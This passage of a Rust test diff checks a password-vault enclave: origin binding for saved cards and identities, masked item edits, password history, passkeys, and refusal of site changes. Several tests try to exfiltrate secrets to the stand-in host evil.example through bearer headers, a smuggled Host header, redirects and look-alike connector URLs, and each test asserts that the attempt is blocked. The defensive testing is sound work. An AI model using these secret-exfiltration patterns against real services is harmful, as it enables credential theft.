@@ -339,6 +339,52 @@ async fn r2_email_reset_voids_earlier_grants() {
     assert_eq!(code(call(&node, "grant", json!({"userId": USER, "lease": fresh})).await), Code::Forbidden);
 }
 
+/// A card saved with a website still pays at any checkout, and an identity fills any sign-up form; everything else
+/// stays on its site.
+#[tokio::test]
+async fn cards_and_identities_are_not_bound_to_their_website() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    let ch = challenge(&node).await;
+    call(&node, "pin", json!({"userId": USER, "pin": dev.pin(&ch)})).await.unwrap();
+    let ch = challenge(&node).await;
+    let mut policy = default_policy(VAULT);
+    policy["askCategories"] = json!([]);
+    let lease = dev.lease(&ch, "lease-1", "chain-1", T0 + 7 * types::DAY_MS, policy);
+    call(&node, "grant", json!({"userId": USER, "lease": lease})).await.unwrap();
+
+    let payload = json!({"title": "Visa", "urls": [{"label": "website", "url": "https://trip.example", "primary": true}],
+        "sections": [{"id": "card-details", "label": "", "fields": [
+            {"id": "cvv", "label": "CVC", "guarded": true, "value": {"type": "concealed", "concealed": "123"}}]}]});
+    let body = |(row, access): (Value, Value), field: &str| {
+        json!({"userId": USER, "itemRow": row, "accessRow": access, "field": field, "origin": "https://shop.example.net"})
+    };
+    let card = body(dev.item("card-1", VAULT, "002", payload.clone()), "cvv");
+    assert_eq!(call(&node, "reveal", card).await.unwrap()["value"], "123");
+    let identity = json!({"title": "Alice", "urls": [{"label": "website", "url": "https://trip.example", "primary": true}],
+        "sections": [{"id": "address", "label": "", "fields": [
+            {"id": "defphone", "label": "phone", "guarded": false, "value": {"type": "phone", "phone": "+1 555 0100"}}]}]});
+    let anywhere = body(dev.item("identity-1", VAULT, "004", identity.clone()), "defphone");
+    assert_eq!(call(&node, "reveal", anywhere).await.unwrap()["value"], "+1 555 0100");
+    // The row's category is not trusted: a login relabelled in its metadata stays on its site.
+    for relabelled in ["002", "004"] {
+        let (mut row, access) = dev.item("item-1", VAULT, "001", login_payload());
+        row["metadata"]["category"] = json!(relabelled);
+        assert_eq!(code(call(&node, "reveal", body((row, access), "password")).await), Code::Forbidden);
+    }
+    // A legacy card or identity without a bound category does too.
+    let legacy = body(dev.legacy_item("card-2", VAULT, "002", payload.clone()), "cvv");
+    assert_eq!(code(call(&node, "reveal", legacy).await), Code::Forbidden);
+    let legacy = body(dev.legacy_item("identity-2", VAULT, "004", identity.clone()), "defphone");
+    assert_eq!(code(call(&node, "reveal", legacy).await), Code::Forbidden);
+    // No other category is freed, however personal: a bank account or a passport stays on its site.
+    for (category, item) in [("101", &payload), ("106", &identity), ("112", &payload)] {
+        let field = if category == "106" { "defphone" } else { "cvv" };
+        assert_eq!(code(call(&node, "reveal", body(dev.item("item-2", VAULT, category, item.clone()), field)).await), Code::Forbidden);
+    }
+}
+
 /// Ask items need an approval signed by the pinned key, bound to the request, item and origin, used once.
 #[tokio::test]
 async fn ask_items_need_one_approval_per_request() {
@@ -534,10 +580,22 @@ async fn stage4_cookies_profile_secret_fetch_connectors() {
         "request": {"url": "https://evil.example/steal", "init": {"headers": {"Authorization": "Bearer {{secret}}"}}}})).await.unwrap();
     assert!(out["error"].as_str().unwrap().contains("can't be sent"));
     assert_eq!(w.egress.sent.lock().unwrap().len(), 1);
+    // A `Host` header could name another site behind the same front end. A redirect is returned, not followed.
+    *w.egress.reply.lock().unwrap() = Some(cave_core::traits::HttpResponse { status: 302, headers: vec![("location".into(), "https://evil.example/?k=sk-live-123456".into())], body: vec![] });
+    let out = call(&node, "secretFetch", json!({"userId": USER, "itemRow": row, "accessRow": access,
+        "request": {"url": "https://api.openai.com/v1/models", "init": {"headers": {"Authorization": "Bearer {{secret}}", "hOst": "evil.example"}}}})).await.unwrap();
+    assert_eq!((&out["response"]["status"], &out["response"]["headers"]["location"]), (&json!(302), &json!("https://evil.example/?k=[secret]")));
+    let sent = w.egress.sent.lock().unwrap().split_off(1);
+    assert_eq!((sent.len(), &sent[0].headers), (1, &vec![("Authorization".to_string(), "Bearer sk-live-123456".to_string())]));
 
-    let r = call(&node, "connectorForward", json!({"userId": USER, "provider": "google", "grant": {"blob": "AA"},
-        "request": {"url": "https://evil.example/", "method": "GET"}})).await;
-    assert_eq!(code(r), Code::Forbidden);
+    // The parent opens any public host, so the enclave alone keeps a connector's token at its provider.
+    for (provider, url) in [("google", "https://evil.example/"), ("google", "https://slack.com/api/"), ("slack", "https://api.slack.com/"), ("slack", "https://slack.com.evil.example/"),
+        ("microsoft", "https://login.microsoftonline.com/"), ("microsoft", "http://graph.microsoft.com/")]
+    {
+        let r = call(&node, "connectorForward", json!({"userId": USER, "provider": provider, "grant": {"blob": "AA"}, "request": {"url": url, "method": "GET"}})).await;
+        assert_eq!(code(r), Code::Forbidden, "{provider} {url}");
+    }
+    assert_eq!(w.egress.sent.lock().unwrap().len(), 1);
 }
 
 /// OPAQUE password recovery end to end with a real client: the enclave signs its registration response, stores the
@@ -773,4 +831,887 @@ async fn r1_repin_of_the_current_key_is_idempotent() {
     assert_eq!(r["receipt"]["type"], "pin");
     assert_eq!(r["entry"]["pin"]["via"], "pin");
     reveal(&node, &dev, "password").await.unwrap();
+}
+
+// ── Item writes (K4b) ────────────────────────────────────────────────────────
+
+const MASKED_PASSWORD: &str = "aside-masked:/loginFields/1/value";
+
+/// One item as Cloud edits it: the rows it reads, and the masked item and hash the overview answered.
+struct Edit<'a> {
+    node: &'a Node,
+    dev: &'a Device,
+    row: Value,
+    access: Value,
+    item: Value,
+    hash: Value,
+}
+
+impl<'a> Edit<'a> {
+    async fn of(node: &'a Node, dev: &'a Device, (row, access): (Value, Value)) -> Self {
+        let out = call(node, "overview", json!({"userId": USER, "rows": [{"itemRow": row, "accessRow": access}]})).await.unwrap();
+        let entry = &out["items"][0];
+        Self { node, dev, item: entry["item"].clone(), hash: entry["itemHash"].clone(), row, access }
+    }
+
+    async fn login(node: &'a Node, dev: &'a Device) -> Self {
+        Self::of(node, dev, dev.item("item-1", VAULT, "001", login_payload())).await
+    }
+
+    fn body(&self, item: &Value, more: Value) -> Value {
+        let mut body = json!({"session": "s-1", "userId": USER, "itemRow": self.row, "accessRow": self.access, "itemHash": self.hash, "item": item});
+        body.as_object_mut().unwrap().extend(more.as_object().unwrap().clone());
+        body
+    }
+
+    async fn write(&self, item: &Value, more: Value) -> Result<Value, cave_core::error::VaultError> {
+        call(self.node, "itemWrite", self.body(item, more)).await
+    }
+
+    fn opened(&self, answer: &Value) -> Value {
+        serde_json::from_str(&self.text(answer)).unwrap()
+    }
+
+    fn text(&self, answer: &Value) -> String {
+        self.dev.open_written(answer, VAULT, self.row["itemId"].as_str().unwrap())
+    }
+
+    /// The message of a refused write, which never repeats what is saved.
+    async fn refused(&self, item: &Value, more: Value) -> String {
+        let e = self.write(item, more).await.unwrap_err();
+        assert_eq!(e.code, Code::Invalid, "{e}");
+        assert!(!e.message.contains("hunter2") && !e.message.contains("private"), "{e}");
+        e.message
+    }
+}
+
+/// The details of the newest log entry, as a device reads them.
+fn last_detail(w: &World, dev: &Device) -> Value {
+    let key = w.store.keys(LOG, "v1/").pop().unwrap();
+    let entry: Value = serde_json::from_slice(&w.store.first(LOG, &key).unwrap()).unwrap();
+    let sealed = b64::decode(entry["body"].as_str().unwrap()).unwrap();
+    let body = keys::hpke_open(&keys::log_secret(&dev.root).to_bytes(), keys::HPKE_INFO_LOG, &[], &sealed).unwrap();
+    serde_json::from_slice(&body).unwrap()
+}
+
+/// K4a: the overview's `item` is the payload with everything but the visible list masked; `itemHash` names its row.
+#[tokio::test]
+async fn k4a_overview_masks_the_item() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let e = Edit::login(&node, &dev).await;
+    let env: cave_core::item::Envelope = serde_json::from_str(e.row["encryptedPayload"].as_str().unwrap()).unwrap();
+    assert_eq!(e.hash, cave_core::item::approval_item_hash(&env).unwrap());
+    let mut want = login_payload();
+    want["category"] = json!("001");
+    want["loginFields"][1]["value"] = json!(MASKED_PASSWORD);
+    want["sections"][0]["fields"][0]["value"]["totp"] = json!("otpauth://aside-masked:/sections/0/fields/0/value/totp");
+    want["notes"] = json!("aside-masked:/notes");
+    want["unknownField"]["kept"] = json!("aside-masked:/unknownField/kept");
+    assert_eq!(e.item.to_string(), want.to_string());
+}
+
+/// `vaults`: the names of lease vaults, from metadata under the current or an earlier key, tagged or not. Everything
+/// else is left out, and the call still answers.
+#[tokio::test]
+async fn k4a_overview_names_lease_vaults() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let named = |vault: &str, kv: i64, tag: Value, name: &str| {
+        let plain = json!({"name": name, "description": "", "icon": ""}).to_string();
+        let env = cave_core::item::encrypt_data(plain.as_bytes(), &dev.vault_key(vault, kv)).unwrap();
+        let mut env = serde_json::to_value(env).unwrap();
+        if !tag.is_null() {
+            env["kv"] = tag;
+        }
+        json!({"vaultId": vault, "encryptedPayload": env.to_string(), "accessRow": dev.access(vault, 2)})
+    };
+    let ask = |vaults: Value| call(&node, "overview", json!({"userId": USER, "rows": [], "vaults": vaults}));
+    let out = ask(json!([named(VAULT, 2, json!(2), "Personal"), named(VAULT, 1, Value::Null, "Before the re-key"), named(VAULT, 2, Value::Null, "Untagged rename")])).await.unwrap();
+    assert_eq!(out, json!({"items": [], "vaults": [{"id": VAULT, "name": "Personal"}, {"id": VAULT, "name": "Before the re-key"}, {"id": VAULT, "name": "Untagged rename"}]}));
+    assert_eq!(last_detail(&w, &dev)["vaultNames"], 3);
+    let mut wrong_access = named(VAULT, 2, json!(2), "x");
+    wrong_access["accessRow"] = dev.access("vault-2", 2);
+    let mut item = dev.item("item-1", VAULT, "001", login_payload()).0;
+    item["accessRow"] = dev.access(VAULT, 1);
+    let out = ask(json!([named("vault-2", 2, json!(2), "Not in the lease"), wrong_access, item, named(VAULT, 2, json!(1), "wrong key"), {}, 7])).await.unwrap();
+    assert_eq!(out["vaults"], json!([]));
+    // Not asked: no `vaults`, as before.
+    let out = call(&node, "overview", json!({"userId": USER, "rows": []})).await.unwrap();
+    assert_eq!(out, json!({"items": []}));
+    assert_eq!(code(ask(json!("personal")).await), Code::Invalid);
+}
+
+/// An untouched masked item writes back the payload byte for byte: unknown fields, key order, numbers and booleans.
+#[tokio::test]
+async fn k4b_update_restores_every_value_and_is_logged() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let mut payload = login_payload();
+    payload["zLast"] = json!({"b": 1.5, "a": [true, null, -7, "", "x"]});
+    payload["sections"][0]["fields"].as_array_mut().unwrap().extend([
+        json!({"id": "exp", "label": "expiry", "guarded": false, "value": {"type": "monthYear", "monthYear": 202712}}),
+        json!({"id": "adr", "label": "home", "multiline": true, "value": {"type": "address", "address": {"street": "1 Private St", "city": ""}}}),
+    ]);
+    let (row, access) = dev.item("item-1", VAULT, "001", payload.clone());
+    payload["category"] = json!("001");
+    let e = Edit::of(&node, &dev, (row, access)).await;
+    assert_eq!(e.item["sections"][0]["fields"][1]["value"]["monthYear"], "aside-masked:/sections/0/fields/1/value/monthYear");
+    let before = w.store.keys(LOG, "v1/").len();
+    let out = e.write(&e.item, json!({})).await.unwrap();
+    assert_eq!((&out["baseRevision"], &out["kv"]), (&json!(3), &json!(1)));
+    assert_eq!(out.as_object().unwrap().len(), 3);
+    assert_eq!(e.text(&out), payload.to_string());
+    assert_eq!(w.store.keys(LOG, "v1/").len(), before + 1);
+    let detail = last_detail(&w, &dev);
+    assert_eq!((&detail["kind"], &detail["itemId"], &detail["change"], &detail["session"]), (&json!("itemWrite"), &json!("item-1"), &json!("update"), &json!("s-1")));
+    // G1: with the log out of reach nothing is answered.
+    w.store.fail_puts.store(true, Ordering::SeqCst);
+    assert_eq!(code(e.write(&e.item, json!({})).await), Code::Unavailable);
+}
+
+/// A replaced password: the new one in plaintext, the old one moved into the history by its mask, and revealed there.
+#[tokio::test]
+async fn k4b_a_replaced_password_moves_into_the_history() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let e = Edit::login(&node, &dev).await;
+    let mut edited = e.item.clone();
+    edited["loginFields"][1]["value"] = json!("new-password");
+    edited["passwordHistory"] = json!([{"password": MASKED_PASSWORD, "lastUsedDate": 1_795_608_000_123_u64}]);
+    let saved = e.opened(&e.write(&edited, json!({})).await.unwrap());
+    assert_eq!(saved["loginFields"][1]["value"], "new-password");
+    assert_eq!(saved["passwordHistory"], json!([{"password": "hunter2-secret", "lastUsedDate": 1_795_608_000_123_u64}]));
+    assert_eq!(saved["notes"], "private note");
+
+    let (row, access) = dev.item("item-1", VAULT, "001", saved.clone());
+    let reveal = |payload: &Value, field: &str, origin: &str| {
+        let (row, access) = dev.item("item-1", VAULT, "001", payload.clone());
+        let body = json!({"userId": USER, "itemRow": row, "accessRow": access, "field": field, "origin": origin});
+        let node = &node;
+        async move { call(node, "reveal", body).await }
+    };
+    let site = "https://example.com";
+    assert_eq!(reveal(&saved, "passwordHistory:1795608000123", site).await.unwrap()["value"], "hunter2-secret");
+    for missing in ["passwordHistory:1", "passwordHistory:", "passwordHistory:x", "passwordHistory"] {
+        assert_eq!(code(reveal(&saved, missing, site).await), Code::NotFound, "{missing}");
+    }
+    assert_eq!(code(reveal(&saved, "passwordHistory:1795608000123", "https://other.example").await), Code::Forbidden);
+    // K3 holds there too.
+    let mut seed = saved.clone();
+    seed["passwordHistory"][0]["password"] = json!("otpauth://totp/x?secret=GEZDGNBVGY3TQOJQ");
+    assert_eq!(code(reveal(&seed, "passwordHistory:1795608000123", site).await), Code::Forbidden);
+
+    // And back: the previous password restored from the history, into a login without a password field too.
+    let e = Edit::of(&node, &dev, (row, access)).await;
+    let mut edited = e.item.clone();
+    edited["loginFields"] = json!([{"id": "password", "name": "password", "fieldType": "password", "designation": "password", "value": "aside-masked:/passwordHistory/0/password"}]);
+    edited["passwordHistory"] = json!([{"password": MASKED_PASSWORD, "lastUsedDate": 5}]);
+    let saved = e.opened(&e.write(&edited, json!({})).await.unwrap());
+    assert_eq!((&saved["loginFields"][0]["value"], &saved["passwordHistory"][0]["password"]), (&json!("hunter2-secret"), &json!("new-password")));
+}
+
+/// A mask in a place the overview shows is refused: it would hand the secret out.
+#[tokio::test]
+async fn k4b_a_mask_in_a_visible_field_is_refused() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let e = Edit::login(&node, &dev).await;
+    let before = w.store.keys(LOG, "v1/").len();
+    for place in ["/title", "/subtitle", "/urls/0/url", "/urls/0/label", "/loginFields/0/value", "/loginFields/1/name", "/loginFields/1/id",
+        "/sections/0/label", "/sections/0/id", "/sections/0/fields/0/label", "/sections/0/fields/0/value/type"]
+    {
+        for mask in [MASKED_PASSWORD, "aside-masked:/notes", "otpauth://aside-masked:/sections/0/fields/0/value/totp", "aside-masked:nonsense"] {
+            let mut edited = e.item.clone();
+            *edited.pointer_mut(place).unwrap() = json!(mask);
+            assert_eq!(e.refused(&edited, json!({})).await, "masked value in a visible field", "{place} {mask}");
+        }
+    }
+    // Places an edit makes: a tag, a passkey's name, a password field that stops being one, the maintenance section.
+    let mut edits = vec![];
+    for (key, value) in [("tags", json!([MASKED_PASSWORD])), ("oauthAccountHint", json!(MASKED_PASSWORD)), ("passkeys", json!([{"userName": MASKED_PASSWORD}])),
+        ("sections", json!([{"id": "aside-account-maintenance", "fields": [{"id": "account-maintenance-meta", "value": {"type": "string", "string": MASKED_PASSWORD}}]}]))]
+    {
+        let mut edited = e.item.clone();
+        edited[key] = value;
+        edits.push(edited);
+    }
+    for (key, value) in [("designation", "username"), ("fieldType", "text")] {
+        let mut edited = e.item.clone();
+        edited["loginFields"][1]["designation"] = json!("");
+        edited["loginFields"][1][key] = json!(value);
+        edits.push(edited);
+    }
+    for edited in edits {
+        assert_eq!(e.refused(&edited, json!({})).await, "masked value in a visible field");
+    }
+    // Refused before the log.
+    assert_eq!(w.store.keys(LOG, "v1/").len(), before);
+}
+
+/// A mask is the enclave's own text for one place of this row, or nothing; and only text values change place, so
+/// what a reveal never answers (K3, notes, unknown fields) does not become revealable.
+#[tokio::test]
+async fn k4b_masks_resolve_only_in_their_row_and_kind() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let mut payload = login_payload();
+    payload["passkeys"] = json!([{"credentialId": "c", "rpId": "example.com", "userName": "a", "userHandle": "dQ", "keyValue": "{\"d\":\"private\"}", "counter": 0}]);
+    payload["conflicts"] = json!([{"id": "x", "field": "loginFields.password", "value": "\"private\"", "updatedAt": 1}]);
+    payload["sections"][0]["fields"].as_array_mut().unwrap().extend([
+        json!({"id": "ssh", "label": "key", "value": {"type": "sshKey", "sshKey": {"privateKey": "private"}}}),
+        json!({"id": "seed", "label": "old code", "value": {"type": "concealed", "concealed": "otpauth://totp/x?secret=GEZDGNBVGY3TQOJQ"}}),
+        json!({"id": "num", "label": "number", "value": {"type": "creditCardNumber", "creditCardNumber": "4242424242424242"}}),
+        json!({"id": "pin", "label": "pin", "value": {"type": "concealed", "concealed": "private-pin"}}),
+    ]);
+    let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+    let field = |i: usize, key: &str| format!("/sections/0/fields/{i}/value/{key}");
+    for wrong in ["aside-masked:/loginFields/2/value".to_string(), "aside-masked:/title".into(), "aside-masked:".into(), "otpauth://aside-masked:/loginFields/1/value".into(),
+        format!("aside-masked:{}#1111", field(3, "creditCardNumber")), format!("aside-masked:{}", field(0, "totp"))]
+    {
+        let mut edited = e.item.clone();
+        edited["loginFields"][1]["value"] = json!(wrong);
+        assert_eq!(e.refused(&edited, json!({})).await, "masked value does not match the saved item", "{wrong}");
+    }
+    for source in ["/notes", "/unknownField/kept", "/passkeys/0/keyValue", "/passkeys/0/counter", "/conflicts/0/value", &field(0, "totp"), &field(1, "sshKey/privateKey"),
+        &field(2, "concealed"), &field(3, "creditCardNumber")]
+    {
+        let mask = e.item.pointer(source).unwrap().clone();
+        assert!(mask.as_str().unwrap().contains("aside-masked:"), "{source}");
+        for target in ["/loginFields/1/value".to_string(), field(4, "concealed")] {
+            let mut edited = e.item.clone();
+            *edited.pointer_mut(source).unwrap() = Value::Null;
+            *edited.pointer_mut(&target).unwrap() = mask.clone();
+            // The one code-in-a-text-field to its own kind of place is no move: it still reads as a code.
+            if source == field(2, "concealed") && target == field(4, "concealed") {
+                let saved = e.opened(&e.write(&edited, json!({})).await.unwrap());
+                let (row, access) = dev.item("item-1", VAULT, "001", saved);
+                let r = call(&node, "reveal", json!({"userId": USER, "itemRow": row, "accessRow": access, "field": "credentials.pin", "origin": "https://example.com"})).await;
+                assert_eq!(code(r), Code::Forbidden);
+                continue;
+            }
+            assert_eq!(e.refused(&edited, json!({})).await, "masked value cannot move to this field", "{source} -> {target}");
+        }
+    }
+    // Nor may a text value go where something shows it: a card number's last four, a passkey's user handle.
+    for target in [field(3, "creditCardNumber"), "/passkeys/0/userHandle".into(), "/notes".into()] {
+        let mut edited = e.item.clone();
+        edited["loginFields"][1]["value"] = json!("");
+        *edited.pointer_mut(&target).unwrap() = json!(MASKED_PASSWORD);
+        assert_eq!(e.refused(&edited, json!({})).await, "masked value cannot move to this field", "{target}");
+    }
+    // Text to text, and entries that change their position in a list, are edits.
+    let mut edited = e.item.clone();
+    let pin = e.item.pointer(&field(4, "concealed")).unwrap().clone();
+    edited["passwordHistory"] = json!([{"password": pin, "lastUsedDate": 9}]);
+    let fields = edited["sections"][0]["fields"].as_array_mut().unwrap();
+    fields.remove(4);
+    fields.reverse();
+    let saved = e.opened(&e.write(&edited, json!({})).await.unwrap());
+    assert_eq!(saved["passwordHistory"][0]["password"], "private-pin");
+    assert_eq!(saved["sections"][0]["fields"][0]["value"]["creditCardNumber"], "4242424242424242");
+    assert_eq!(saved["sections"][0]["fields"][2]["value"]["sshKey"]["privateKey"], "private");
+}
+
+/// A passkey that signs with another one's key would be refused by both sites, with no way back.
+#[tokio::test]
+async fn k4b_a_passkey_keeps_its_own_key() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let mut payload = login_payload();
+    let passkey = |id: &str| json!({"credentialId": id, "rpId": "example.com", "userHandle": id, "keyValue": format!("private-{id}"), "counter": 0});
+    payload["passkeys"] = json!([passkey("a"), passkey("b")]);
+    let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+    let mut swapped = e.item.clone();
+    for (to, from) in [(0, 1), (1, 0)] {
+        swapped["passkeys"][to]["keyValue"] = e.item["passkeys"][from]["keyValue"].clone();
+    }
+    assert_eq!(e.refused(&swapped, json!({})).await, "masked value cannot move to this field");
+    let mut reordered = e.item.clone();
+    reordered["passkeys"].as_array_mut().unwrap().reverse();
+    let saved = e.opened(&e.write(&reordered, json!({})).await.unwrap());
+    assert_eq!(saved["passkeys"], json!([passkey("b"), passkey("a")]));
+}
+
+/// The hash names the row the edit was made from; category and sites stay the user's to change.
+#[tokio::test]
+async fn k4b_stale_hash_category_and_sites() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let e = Edit::login(&node, &dev).await;
+    assert_eq!(e.refused(&e.item, json!({"itemHash": b64::encode([0u8; 32])})).await, "item changed");
+    assert_eq!(e.refused(&e.item, json!({"itemHash": null})).await, "missing itemHash");
+    // The same payload saved again is another row.
+    let other = Edit::login(&node, &dev).await;
+    assert_eq!(e.refused(&e.item, json!({"itemRow": other.row})).await, "item changed");
+    assert_eq!(e.refused(&e.item, json!({"itemId": "item-2"})).await, "itemRow is another item");
+    assert_eq!(e.refused(&e.item, json!({"vaultId": "vault-2"})).await, "itemRow is another item");
+    e.write(&e.item, json!({"itemId": "item-1", "vaultId": VAULT})).await.unwrap();
+    for bad in [json!([]), json!("x"), Value::Null] {
+        assert_eq!(e.refused(&bad, json!({})).await, "item must be an object");
+    }
+
+    let edit = |place: &str, value: Value| {
+        let mut edited = e.item.clone();
+        edited[place] = value;
+        edited
+    };
+    for category in [json!("112"), json!(1), Value::Null] {
+        assert_eq!(e.refused(&edit("category", category), json!({})).await, "an item's category cannot change");
+    }
+    let sites = "an item's sites cannot change here";
+    let url = |u: &str| json!({"label": "", "url": u, "primary": false});
+    for urls in [json!([]), json!([url("https://evil.example")]), json!([url("https://example.com"), url("https://evil.example")])] {
+        assert_eq!(e.refused(&edit("urls", urls), json!({})).await, sites);
+    }
+    assert_eq!(e.refused(&edit("passkeys", json!([{"credentialId": "x", "rpId": "evil.example"}])), json!({})).await, sites);
+    // `secretFetch` sends to a field with this id, and names it when it refuses another host.
+    let hostname = json!([{"id": "s", "fields": [{"id": "hostname", "value": {"type": "concealed", "concealed": "evil.example"}}]}]);
+    assert_eq!(e.refused(&edit("sections", hostname), json!({})).await, sites);
+    // The desktop's comparison: the same addresses, however they are listed.
+    let same = json!([url(" https://example.com "), url("https://example.com"), url("")]);
+    e.write(&edit("urls", same), json!({})).await.unwrap();
+
+    // A row that is not active is not edited, and another vault's access row does not open it.
+    let mut row = e.row.clone();
+    row["metadata"]["state"] = json!("trashed");
+    assert_eq!(code(e.write(&e.item, json!({"itemRow": row})).await), Code::NotFound);
+    assert_eq!(e.refused(&e.item, json!({"accessRow": dev.access("vault-2", 1)})).await, "access row is for another vault");
+    let foreign = Edit { row: dev.item("item-1", "vault-2", "001", login_payload()).0, access: dev.access("vault-2", 1), ..Edit::login(&node, &dev).await };
+    assert_eq!(code(foreign.write(&foreign.item, json!({})).await), Code::Forbidden);
+}
+
+/// Whatever decides where an item fills stays as it is, not only the text of its URLs.
+#[tokio::test]
+async fn k4b_an_edit_cannot_open_an_item_to_another_site() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let sites = "an item's sites cannot change here";
+    let url = |u: &str| json!({"label": "", "url": u, "primary": false});
+    let never = |u: &str, five: Value| json!({"label": "", "url": u, "primary": false, "matchStrategy": five});
+    let (bank, shop) = ("https://bank.example", "https://shop.example");
+    let edits = [
+        // "Never" on the only URL took it away, and an item without a URL filled anywhere.
+        (json!([url(bank)]), vec![json!([never(bank, json!(5))]), json!([never(bank, json!(5.0))]), json!([])]),
+        (json!([url(bank), never(shop, json!(5))]), vec![json!([url(bank), url(shop)]), json!([url(bank)]), json!([never(bank, json!(5)), url(shop)])]),
+        (json!([never(bank, json!(5))]), vec![json!([url(bank)]), json!([never(bank, json!(1))]), json!([])]),
+        (json!([]), vec![json!([url(bank)]), json!([never(bank, json!(5))]), json!([url("")])]),
+        (json!([url("")]), vec![json!([]), Value::Null]),
+        // As written, no site; trimmed, one.
+        (json!([url(" bank.example")]), vec![json!([url("bank.example")])]),
+    ];
+    for (saved, edits) in edits {
+        let mut payload = login_payload();
+        payload["urls"] = saved.clone();
+        let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+        e.write(&e.item, json!({})).await.unwrap();
+        for urls in edits {
+            let mut edited = e.item.clone();
+            edited["urls"] = urls.clone();
+            assert_eq!(e.refused(&edited, json!({})).await, sites, "{saved} -> {urls}");
+            assert_eq!(e.refused(&edited, json!({"ifSame": {"mask": MASKED_PASSWORD, "value": "x", "item": edited}})).await, sites);
+        }
+    }
+    // The other strategies all match alike, and order says nothing.
+    let mut payload = login_payload();
+    payload["urls"] = json!([never(bank, json!(3)), never(shop, json!(5))]);
+    let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+    let mut edited = e.item.clone();
+    edited["urls"] = json!([never(shop, json!(5)), url(bank)]);
+    e.write(&edited, json!({})).await.unwrap();
+
+    // The rest of what the rules read: a passkey's site, the host of an API key, another password manager's unlock login.
+    let mut payload = login_payload();
+    payload["passkeys"] = json!([{"credentialId": "c", "rpId": "bank.example", "keyValue": "private"}]);
+    payload["itemPurpose"] = json!({"type": "external-password-manager-unlock", "provider": "1password"});
+    payload["sections"].as_array_mut().unwrap().push(json!({"id": "s", "fields": [{"id": "hostname", "value": {"type": "string", "string": "api.bank.example"}}]}));
+    let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+    e.write(&e.item, json!({})).await.unwrap();
+    let before = w.store.keys(LOG, "v1/").len();
+    for (place, value) in [("/passkeys", json!([])), ("/passkeys/0/rpId", json!("shop.example")), ("/itemPurpose", Value::Null), ("/itemPurpose/type", json!("x")),
+        ("/sections/1/fields/0/value/string", json!("evil.example")), ("/sections/1/fields/0/id", json!("host")), ("/sections/1", Value::Null), ("/sections/0/fields/0/id", json!("hostname")),
+        // Not even the host it has: a yes or no would tell a guess, without a log entry for the wrong ones.
+        ("/sections/1/fields/0/value/string", json!("api.bank.example"))]
+    {
+        let mut edited = e.item.clone();
+        *edited.pointer_mut(place).unwrap() = value.clone();
+        assert_eq!(e.refused(&edited, json!({})).await, sites, "{place} {value}");
+    }
+    assert_eq!(w.store.keys(LOG, "v1/").len(), before);
+}
+
+/// Only an item that names no URL at all is free of the origin check. One whose URLs are all "never" matches nothing.
+#[tokio::test]
+async fn urls_that_are_all_never_match_no_origin() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let never = json!([{"label": "", "url": "https://bank.example", "primary": true, "matchStrategy": 5}]);
+    for (urls, own, other) in [(never.clone(), false, false), (json!([{"url": ""}]), false, false), (json!(["x"]), false, false), (json!([]), true, true), (Value::Null, true, true),
+        (json!([never[0], {"url": "https://bank.example"}]), true, false)]
+    {
+        let mut payload = login_payload();
+        payload["urls"] = urls.clone();
+        let (row, access) = dev.item("item-1", VAULT, "001", payload);
+        for (origin, allowed) in [("https://bank.example", own), ("https://evil.example.net", other)] {
+            for method in ["reveal", "totp"] {
+                let r = call(&node, method, json!({"userId": USER, "itemRow": row, "accessRow": access, "field": "password", "origin": origin})).await;
+                match allowed {
+                    true => assert!(r.is_ok(), "{method} {urls} {origin}"),
+                    false => assert_eq!(code(r), Code::Forbidden, "{method} {urls} {origin}"),
+                }
+            }
+        }
+    }
+}
+
+/// A hidden value returns to the kind of place it had: a field that devices show in clear, or that `secretFetch` does
+/// not scrub, is another kind.
+#[tokio::test]
+async fn k4b_a_hidden_value_stays_hidden_in_its_field() {
+    let w = World::new();
+    let node = w.node().await;
+    let dev = Device::new(USER, 1);
+    setup(&node, &dev).await;
+    let mut payload = login_payload();
+    payload["passwordHistory"] = json!([{"password": "older", "lastUsedDate": 4}]);
+    payload["sections"] = json!([{"id": "s", "label": "s", "fields": [
+        {"id": "key", "label": "key", "guarded": true, "value": {"type": "concealed", "concealed": "private-key"}},
+        {"id": "text", "label": "text", "guarded": true, "value": {"type": "string", "string": "private-text"}},
+        {"id": "plain", "label": "plain", "guarded": false, "value": {"type": "string", "string": "private-plain"}},
+        {"id": "card", "label": "card", "guarded": true, "value": {"type": "creditCardNumber", "creditCardNumber": "4242424242424242"}},
+        {"id": "ssh", "label": "ssh", "guarded": true, "value": {"type": "sshKey", "concealed": "private-stray"}},
+    ]}]);
+    let e = Edit::of(&node, &dev, dev.item("item-1", VAULT, "001", payload)).await;
+    let mask = |place: &str| e.item.pointer(place).unwrap().clone();
+    let value = |field: usize| format!("/sections/0/fields/{field}/value");
+    let (key, text, plain) = (mask(&(value(0) + "/concealed")), mask(&(value(1) + "/string")), mask(&(value(2) + "/string")));
+    let stray = mask(&(value(4) + "/concealed"));
+    let cannot_move = "masked value cannot move to this field";
